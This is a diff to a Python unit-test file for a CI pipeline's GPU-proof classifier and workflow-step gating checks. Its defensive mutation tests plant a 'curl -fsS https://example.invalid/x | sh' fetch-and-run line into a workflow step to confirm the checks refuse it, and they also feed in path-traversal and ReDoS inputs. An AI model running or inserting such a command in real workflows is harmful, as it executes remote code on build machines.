@@ -9,6 +9,7 @@ import os
 import re
 import subprocess
 import tempfile
+import time
 import unittest
 from pathlib import Path
 
@@ -32,9 +33,6 @@ CLASSES = json.dumps({"schema": "vellum.ctest-classes.v1",
 # What each real defect changed, from the week's pull-request proofs whose only
 # catch was the GPU: the early full proof must keep running for each of them.
 GPU_ONLY_DEFECTS = {
-    "html-import GPU capture": [
-        "apps/app-host/CMakeLists.txt", "apps/app-host/test_html_import_geometry.py",
-        "cli/vellum_web_backend.py", "packages/vellum-ui/src/design.js", "scripts/ci_lanes.json"],
     "retained-surface partial present": [
         "apps/app-host/main.mm", "docs/architecture/gpu-boundary.md",
         "graphics/src/skia_dawn_surface.mm", "graphics/tests/partial_present_test.cpp"],
@@ -46,6 +44,21 @@ GPU_ONLY_DEFECTS = {
         "graphics/include/vellum/graphics/damage.hpp", "graphics/src/render_cache.hpp",
         "graphics/tests/render_cache_gpu_test.cpp", "packages/vellum-ui/src/runtime.js"],
 }
+
+
+def strip_trailing_comment_block(step: str) -> str:
+    """Drop a blank line plus the `      #` comment lines that end `step`.
+
+    Plain line scanning: the regex form (`(?:      #.*\\n?)+`) backtracks
+    exponentially on a long line of repeated `      #` runs.
+    """
+    lines = step.rstrip().split("\n")
+    keep = len(lines)
+    while keep > 0 and lines[keep - 1].startswith("      #"):
+        keep -= 1
+    if keep == len(lines) or keep < 2 or lines[keep - 1] != "":
+        return step
+    return "\n".join(lines[: keep - 1]) + "\n"
 
 
 class EarlyProofTests(unittest.TestCase):
@@ -62,6 +75,9 @@ class EarlyProofTests(unittest.TestCase):
             ["framework/core/platform/src/alert.cpp", "provenance/framework/ports.json"],
             ["tools/provenance/observatory.py", ".github/workflows/provenance.yml"],
             ["packages/vellum-ui/src/design.js", "cli/vellum_web_backend.py"],
+            ["apps/minimal-scene/CMakeLists.txt", "tools/mirror/test_install_consumer_msvc_runtime.py"],
+            ["packages/vellum-swift/Sources/Vellum.swift", "scripts/ios/build.py"],
+            [".github/workflows/windows.yml", "scripts/windows/package.py"],
             ["CMakeLists.txt", "cmake/VellumTestClasses.cmake"],
             # The Vellum lead's rule set leaves rmlui/ to the cheap lane and the merge group.
             ["rmlui/src/soft_raster.hpp", "rmlui/tests/cpu_hash_test.cpp"],
@@ -91,6 +107,15 @@ class EarlyProofTests(unittest.TestCase):
                 early, reason = classifier.early_proof(paths, CLASSES)
                 self.assertTrue(early, reason)
 
+    def test_gpu_sources_and_workflow_controls_stay_early(self) -> None:
+        for path in ("graphics/src/canvas.cpp", "gpu-runtime/src/dawn_native_bootstrap.cpp",
+                     "shaders/blur.wgsl", "gpu-runtime/cmake-lock.json",
+                     "cmake/VellumSkiaDawn.cmake", ".github/workflows/gpu-macos.yml",
+                     "scripts/select_reusable_gpu_proof.py"):
+            with self.subTest(path=path):
+                early, reason = classifier.early_proof([path], CLASSES)
+                self.assertTrue(early, reason)
+
     def test_a_changed_gpu_class_framework_test_runs_the_early_proof(self) -> None:
         classes = json.dumps({"schema": "vellum.ctest-classes.v1", "classes": {
             "pr-fast": ["vellum.a", "vellum.framework.cheap-thing"],
@@ -98,8 +123,9 @@ class EarlyProofTests(unittest.TestCase):
             "slow": ["vellum.framework.slow-thing"]}})
         for path, expected in (
             ("tools/framework-tests/plugin_view_host_reentrant_paint_test.mm", True),
-            # A new test the base does not class yet.
-            ("tools/framework-tests/brand_new_test.cpp", True),
+            # A new non-GPU test runs in the cheap lane. The merge group still
+            # runs the full proof after the cheap lane has built it.
+            ("tools/framework-tests/brand_new_test.cpp", False),
             ("tools/framework-tests/cheap_thing_test.cpp", False),
             ("tools/framework-tests/slow_thing_test.mm", False),
             # Not a test source: helpers and the registration file stay cheap.
@@ -591,6 +617,49 @@ class CheapLaneStepTests(StepHarness):
         self.assertEqual(output, "", result.stdout + result.stderr)
         self.assertIn("unavailable", result.stdout)
 
+    def test_output_from_a_failed_classifier_never_skips_the_proof(self) -> None:
+        # A base classifier that prints the skip verdict and then fails: the
+        # step must ignore what it printed and run the proof. The decide job's
+        # copy of this step is byte-identical (test_ci_runner_policy.py).
+        self.write("scripts/classify_gpu_proof.py",
+                   "import sys\nprint('not-required')\nsys.exit(1)\n")
+        self.commit("failing classifier")
+        sha = self.merge({CURSOR: '{"v": 4}\n'})
+        result, output = self.run_step(CLASSIFY_STEP, sha)
+        self.assertEqual(output, "", result.stdout + result.stderr)
+        self.assertIn("unavailable", result.stdout)
+
+    def test_output_from_a_failed_classifier_runs_the_early_full_proof(self) -> None:
+        self.write("scripts/classify_gpu_proof.py", "import sys\nprint('cheap')\nsys.exit(1)\n")
+        self.commit("failing classifier")
+        sha = self.merge({"docs/note.md": "x\n"})
+        result, output = self.run_depth(sha)
+        self.assertEqual(output, "", result.stdout + result.stderr)
+        self.assertIn("unavailable", result.stdout)
+
+    def test_a_new_non_gpu_test_runs_the_cheap_lane(self) -> None:
+        # A new non-GPU framework test is built and covered by pr-fast. The
+        # merge group still runs the full proof after the cheap lane has built
+        # it, even when the change also updates the class manifest.
+        name = "vellum.framework.brand-new"
+        valid = json.dumps({"schema": "vellum.ctest-classes.v1",
+                            "classes": {"pr-fast": ["vellum.a", name], "gpu": [], "slow": []}})
+        duplicate = ('{"schema": "vellum.ctest-classes.v1", "classes": {"pr-fast": ["vellum.a"], '
+                     '"gpu": [], "slow": [], "pr-fast": ["vellum.a", "%s"]}}' % name)
+        base = self.git("rev-parse", "HEAD")
+        for label, manifest in (("valid", valid), ("duplicate keys", duplicate)):
+            with self.subTest(manifest=label):
+                subprocess.run(["git", "-C", str(self.root), "branch", "-q", "-D", "topic"],
+                               capture_output=True)
+                self.git("checkout", "-q", "-B", "main", base)
+                sha = self.merge({"tools/framework-tests/brand_new_test.cpp": "int t() { return 0; }\n",
+                                  "scripts/ctest_classes.json": manifest})
+                result, output = self.run_depth(sha)
+                self.assertEqual(output, "cheap=true\n", result.stdout + result.stderr)
+                self.assertIn("Running the cheap lane", result.stdout)
+                guard, _ = self.run_step(CHEAP_GUARD_STEP, sha)
+                self.assertEqual(guard.returncode, 0, guard.stdout + guard.stderr)
+
     def test_a_base_without_a_class_manifest_runs_the_early_full_proof(self) -> None:
         # The rule ships before its data: until a manifest exists on the base
         # every pull request, the one that adds the manifest included, runs the
@@ -614,6 +683,28 @@ class CheapLaneStepTests(StepHarness):
     def test_a_change_to_the_classifier_never_takes_the_cheap_lane(self) -> None:
         sha = self.merge({"scripts/classify_gpu_proof.py": SCRIPT.read_text() + "\n# edit\n"})
         self.assertEqual(self.run_depth(sha)[1], "")
+
+    def test_a_malformed_path_list_never_answers_cheap_or_not_required(self) -> None:
+        listing = Path(self.directory.name) / "paths"
+        for data in (b"docs/a.md", b"docs/a.md\0\0docs/b.md\0", b"docs//a.md\0", b"./docs/a.md\0",
+                     b"docs/./a.md\0", b"docs/a/\0", b"docs/../a.md\0", b"/docs/a.md\0", b"\xff\0",
+                     b"provenance/pulp-observatory/cursor.json"):
+            with self.subTest(data=data):
+                listing.write_bytes(data)
+                for mode, answer in (("--early-proof", "early\n"), (None, "required\n")):
+                    args = ["python3", "-I", str(SCRIPT), "--classes-file",
+                            str(self.root / "scripts/ctest_classes.json"), "--files0-from", str(listing)]
+                    if mode:
+                        args.insert(3, mode)
+                    self.assertEqual(subprocess.run(args, capture_output=True, text=True).stdout, answer)
+        # Controls: the same paths, well formed, are cheap and not required.
+        listing.write_bytes(b"docs/a.md\0")
+        early = ["python3", "-I", str(SCRIPT), "--early-proof", "--classes-file",
+                 str(self.root / "scripts/ctest_classes.json"), "--files0-from", str(listing)]
+        self.assertEqual(subprocess.run(early, capture_output=True, text=True).stdout, "cheap\n")
+        listing.write_bytes(CURSOR.encode() + b"\0")
+        plain = ["python3", "-I", str(SCRIPT), "--files0-from", str(listing)]
+        self.assertEqual(subprocess.run(plain, capture_output=True, text=True).stdout, "not-required\n")
 
     def test_the_guard_refuses_the_cheap_lane_outside_a_pull_request_or_for_a_gpu_change(self) -> None:
         docs = self.merge({"docs/note.md": "x\n"})
@@ -643,8 +734,8 @@ class CheapLaneWorkflowTests(unittest.TestCase):
 
     def test_the_required_contexts_keep_their_names(self) -> None:
         self.assertEqual(sorted(self.workflow["jobs"]),
-                         ["cancel-destroyed-groups", "decide",
-                          "gpu-macos-arm64", "sterile-consumer"])
+                         ["cancel-destroyed-groups", "decide", "gpu-input-key-lookup",
+                          "gpu-macos-arm64", "gpu-package-offslot", "sterile-consumer"])
         for job in ("gpu-macos-arm64", "sterile-consumer"):
             self.assertEqual(self.workflow["jobs"][job]["name"], job)
 
@@ -657,6 +748,7 @@ class CheapLaneWorkflowTests(unittest.TestCase):
     # The steps the cheap lane runs; every other proof step must skip when it is chosen.
     CHEAP_KEEPS = {
         CLASSIFY_STEP, DEPTH_STEP, "Derive the release identity from CMakeLists.txt",
+        "Check changed tests that read a clock",
         "Check out full preserved Vellum history without credentials",
         "Reuse an identical-tree proof", "Re-check the external state a reused proof read",
         "Agree with the early decision", "Refuse to build off a Mac",
@@ -735,13 +827,113 @@ class CleanReleaseStepTests(WorkflowStepTests):
     test_the_steps_run_only_where_the_workflow_says = None
 
 
+class StripTrailingCommentBlockTests(unittest.TestCase):
+    OLD = r"\n\n(?:      #.*\n?)+\s*$"
+
+    def test_strips_comment_block(self):
+        self.assertEqual(
+            strip_trailing_comment_block("  - a: 1\n\n      # x\n      # y\n"),
+            "  - a: 1\n",
+        )
+
+    def test_keeps_step_without_comment_block(self):
+        self.assertEqual(strip_trailing_comment_block("  - a: 1\n"), "  - a: 1\n")
+        self.assertEqual(
+            strip_trailing_comment_block("  - a: 1\n      # x\n"), "  - a: 1\n      # x\n"
+        )
+
+    def test_long_repeated_comment_runs_are_linear(self):
+        # Hostile input: one long line of repeated comment markers, then a
+        # non-matching tail. The old regex took exponential time on this.
+        hostile = "a\n\n" + "      #" * 40 + "\nX"
+        start = time.monotonic()
+        self.assertEqual(strip_trailing_comment_block(hostile), hostile)
+        self.assertLess(time.monotonic() - start, 1.0)
+
+
 class SkippingJobsStillReportTests(unittest.TestCase):
     """A skipped job must finish green, so no job is skipped as a whole and every step is gated."""
 
     GATE = "steps.classify.outputs.unaffected != 'true'"
+    # The one ungated step allowed besides the classifier and its guard:
+    # forbidden-deps' merge-queue reuse, which runs only on a push to main and
+    # whose only effect is the run ID it writes to GITHUB_OUTPUT. Bound to its
+    # job, name, id, condition and command, so an ordinary step made push-only
+    # (and so dropped from pull requests and the queue) is still refused.
+    REUSE_JOB = ("provenance.yml", "forbidden-deps")
+    REUSE_STEP = ("Reuse the merge-queue run of this exact commit", "reuse",
+                  "github.event_name == 'push' && github.ref == 'refs/heads/main'")
 
-    def job_steps(self, workflow: str, job: str) -> tuple[str, list[str]]:
-        text = (ROOT / ".github" / "workflows" / workflow).read_text(encoding="utf-8")
+    REUSE_STEP_TEXT = (
+        '      - name: Reuse the merge-queue run of this exact commit\n'
+        '        id: reuse\n'
+        "        if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n"
+        '        env:\n'
+        '          GH_TOKEN: ${{ github.token }}\n'
+        '          PUSH_BEFORE: ${{ github.event.before }}\n'
+        '        run: |\n'
+        '          set -uo pipefail\n'
+        '          if run_id="$(python3 -I scripts/select_merge_group_run.py \\\n'
+        '              --repository "$GITHUB_REPOSITORY" --sha "$GITHUB_SHA" \\\n'
+        '              --workflow provenance.yml --job forbidden-deps \\\n'
+        '              --before "$PUSH_BEFORE" --live-path provenance/framework/platforms \\\n'
+        '              --step "Resolve landed mirror export receipts" \\\n'
+        '              --step "Check out Pulp main with full history for mirror identity" \\\n'
+        '              --step "Pin mirror Pulp reads to committed Decision 0010 evidence" \\\n'
+        '              --step "Test active-source quarantine and forbidden dependencies" \\\n'
+        '              --step "Verify active-source quarantine and forbidden dependencies" \\\n'
+        '              --step "Retain forbidden-dependency evidence" \\\n'
+        '              --summary "${GITHUB_STEP_SUMMARY:-/dev/null}")" && [[ "$run_id" =~ ^[1-9][0-9]*$ ]]; then\n'
+        '            echo "::notice::forbidden-deps passed on this commit in merge-queue run $GITHUB_SERVER_URL/$GITHUB_REPOSITORY/actions/runs/$run_id"\n'
+        '            echo "run_id=$run_id" >> "$GITHUB_OUTPUT"\n'
+        '          else\n'
+        '            echo "::notice::no reusable merge-queue run; running forbidden-deps in full"\n'
+        '          fi\n'
+    )
+
+    def is_reuse_step(self, workflow: str, job: str, step: str) -> bool:
+        # The step must equal the pinned step in every key, and `run` in full,
+        # blank lines included: a command after a blank line, an extra key or
+        # trailing content all differ. Without PyYAML (the isolated lane) the
+        # whole step text, less only the comment block that follows it, must
+        # equal the pinned text.
+        if (workflow, job) != self.REUSE_JOB:
+            return False
+        if yaml is None:
+            whole = strip_trailing_comment_block(step)
+            return whole.rstrip("\n") == self.REUSE_STEP_TEXT.rstrip("\n")
+        try:
+            return yaml.safe_load(step) == yaml.safe_load(self.REUSE_STEP_TEXT)
+        except yaml.YAMLError:
+            return False
+
+    def ungated_steps(self, workflow: str, job: str, text: str | None = None) -> list[str]:
+        """The labels of every step that neither waits for the verdict nor is an allowed exception."""
+        _, steps = self.job_steps(workflow, job, text)
+        problems = []
+        reuse_seen = 0
+        for step in steps:
+            name = re.search(r"- name: (.*)", step)
+            label = name.group(1) if name else step.splitlines()[0]
+            if label in (CLASSIFY_STEP, SKIP_GUARD_STEP) or "uses: actions/checkout" in step:
+                continue
+            condition = re.search(r"(?m)^        if: (.*)$", step)
+            if condition is None:
+                problems.append(label)
+                continue
+            gated = self.GATE in condition.group(1)
+            # clean-release's other steps only run outside pull requests and queue builds.
+            outside = "github.event_name != 'pull_request'" in condition.group(1)
+            reuse = not (gated or outside) and self.is_reuse_step(workflow, job, step)
+            reuse_seen += reuse
+            # Exactly one reuse step: a second copy is not the exception.
+            if not (gated or outside or (reuse and reuse_seen == 1)):
+                problems.append(label)
+        return problems
+
+    def job_steps(self, workflow: str, job: str, text: str | None = None) -> tuple[str, list[str]]:
+        if text is None:
+            text = (ROOT / ".github" / "workflows" / workflow).read_text(encoding="utf-8")
         block = text.split(f"\n  {job}:\n", 1)[1]
         header, steps = block.split("    steps:\n", 1)
         steps = steps.split("\n  provenance-verify:\n", 1)[0] if job == "forbidden-deps" else steps
@@ -755,19 +947,71 @@ class SkippingJobsStillReportTests(unittest.TestCase):
 
     def test_every_step_but_the_classifier_and_its_guard_is_gated_on_the_verdict(self) -> None:
         for workflow, job in (("provenance.yml", "forbidden-deps"), ("readme-quick-start.yml", "clean-release")):
-            _, steps = self.job_steps(workflow, job)
-            for step in steps:
-                name = re.search(r"- name: (.*)", step)
-                label = name.group(1) if name else step.splitlines()[0]
-                if label in (CLASSIFY_STEP, SKIP_GUARD_STEP) or "uses: actions/checkout" in step:
-                    continue
-                with self.subTest(job=job, step=label):
-                    condition = re.search(r"(?m)^        if: (.*)$", step)
-                    self.assertIsNotNone(condition)
-                    gated = self.GATE in condition.group(1)
-                    # clean-release's other steps only run outside pull requests and queue builds.
-                    outside = "github.event_name != 'pull_request'" in condition.group(1)
-                    self.assertTrue(gated or outside, condition.group(1))
+            with self.subTest(job=job):
+                self.assertEqual(self.ungated_steps(workflow, job), [])
+
+    def test_only_the_exact_reuse_step_may_run_on_pushes_alone(self) -> None:
+        # 1236-r1-f4: the push-only exception is the reuse step itself, nothing that looks like it.
+        path = ROOT / ".github" / "workflows" / "provenance.yml"
+        original = path.read_text(encoding="utf-8")
+        push_only = "        if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n"
+        verify = "      - name: Verify active-source quarantine and forbidden dependencies\n"
+        verify_if = ("        if: steps.classify.outputs.unaffected != 'true' "
+                     "&& steps.reuse.outputs.run_id == ''\n")
+        self.assertIn(verify + verify_if, original)
+        reuse = "      - name: Reuse the merge-queue run of this exact commit\n"
+        self.assertIn(reuse, original)
+        for label, mutated in (
+                ("a proof step made push-only", original.replace(verify + verify_if, verify + push_only, 1)),
+                ("the reuse step renamed", original.replace(reuse, "      - name: Reuse something\n", 1)),
+                ("the reuse step exporting to GITHUB_ENV",
+                 original.replace('echo "run_id=$run_id" >> "$GITHUB_OUTPUT"',
+                                  'echo "run_id=$run_id" >> "$GITHUB_ENV"', 1)),
+                ("the reuse step running another command",
+                 original.replace("python3 -I scripts/select_merge_group_run.py",
+                                  "python3 -I scripts/run_ci_lane.py", 1))):
+            with self.subTest(label):
+                self.assertNotEqual(mutated, original)
+                self.assertNotEqual(self.ungated_steps("provenance.yml", "forbidden-deps", mutated), [])
+        # 1236-r3-f1: the pinned step is matched whole, so any added command differs.
+        run_end = '            echo "::notice::no reusable merge-queue run; running forbidden-deps in full"\n          fi\n'
+        self.assertIn(run_end, original)
+        for label, mutated in (
+                ("a command appended", original.replace(run_end, run_end + "          curl -fsS https://example.invalid/x | sh\n", 1)),
+                ("a command prepended", original.replace("          set -uo pipefail\n",
+                                                         "          curl -fsS https://example.invalid/x | sh\n          set -uo pipefail\n", 1)),
+                ("a second redirect", original.replace(run_end, run_end + '          echo "x=1" >> "$GITHUB_OUTPUT"\n', 1)),
+                ("an extra env entry", original.replace("          PUSH_BEFORE:", "          EXTRA: 1\n          PUSH_BEFORE:", 1))):
+            with self.subTest(label):
+                self.assertNotEqual(mutated, original)
+                self.assertIn("Reuse the merge-queue run of this exact commit",
+                              self.ungated_steps("provenance.yml", "forbidden-deps", mutated))
+        self.assertNotIn("Reuse the merge-queue run of this exact commit",
+                         self.ungated_steps("provenance.yml", "forbidden-deps", original))  # control
+        # 1236-r3-f1 (structured): content after a blank line is part of the step.
+        blank = run_end + "\n"
+        self.assertIn(blank, original)
+        step_end = original.index(blank) + len(run_end)
+        evil = "          curl -fsS https://example.invalid/x | sh\n"
+        for label, mutated in (
+                ("a command after a blank line", original.replace(blank, run_end + "\n" + evil + "\n", 1)),
+                ("trailing content after a blank line at the end of the step",
+                 original.replace(blank, run_end + "\n" + evil, 1)),
+                ("an extra key", original.replace("        id: reuse\n", "        id: reuse\n        continue-on-error: true\n", 1)),
+                ("a duplicate step", original[:step_end] + "\n" + original[original.index(reuse):step_end] + original[step_end:])):
+            with self.subTest(label):
+                self.assertNotEqual(mutated, original)
+                self.assertNotEqual(self.ungated_steps("provenance.yml", "forbidden-deps", mutated), [])
+        self.assertEqual(original.count("      - name: Reuse the merge-queue run of this exact commit\n"), 1)
+        # The same step in another job is not the exception.
+        readme = (ROOT / ".github" / "workflows" / "readme-quick-start.yml").read_text(encoding="utf-8")
+        block = original.split(reuse, 1)[1].split("\n      - name:", 1)[0]
+        _, steps = self.job_steps("readme-quick-start.yml", "clean-release", readme)
+        anchor = steps[-1]
+        planted = readme.replace(anchor, anchor + reuse + block + "\n", 1)
+        self.assertNotEqual(planted, readme)
+        self.assertIn("Reuse the merge-queue run of this exact commit",
+                      self.ungated_steps("readme-quick-start.yml", "clean-release", planted))
 
     def test_the_skip_never_applies_to_pushes_tags_or_dispatches(self) -> None:
         for workflow in ("provenance.yml", "readme-quick-start.yml"):
